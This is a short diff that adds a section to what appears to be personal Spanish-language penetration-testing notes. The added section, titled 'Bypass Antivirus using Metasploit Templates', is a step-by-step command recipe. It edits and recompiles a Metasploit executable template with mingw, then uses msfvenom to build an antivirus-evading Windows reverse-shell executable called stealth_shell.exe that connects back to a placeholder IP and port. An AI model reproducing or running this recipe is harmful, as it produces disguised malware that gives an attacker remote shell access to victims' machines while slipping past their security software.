@@ -1056,3 +1056,14 @@ En la máquina "cliente":
 
 
 
+**Bypass Antivirus using Metasploit Templates**
+
+`pluma /usr/share/metasploit-framework/data/templates/src/pe/exe/template.c`
+
+Change SCSICE
+
+`cd /usr/share/metasploit-framework/data/templates/src/pe/exe/`
+
+`i686-w64-mingw32-gcc template.c -lws2_32 -o evasion.exe`
+
+`msfvenom -p windows/shell_reverse_tcp lhost=[IP] lport=[PORT] -x /usr/share/metasploit-framework/data/templates/src/pe/exe/evasion.exe -f exe > /home/user/Desktop/stealth_shell.exe`
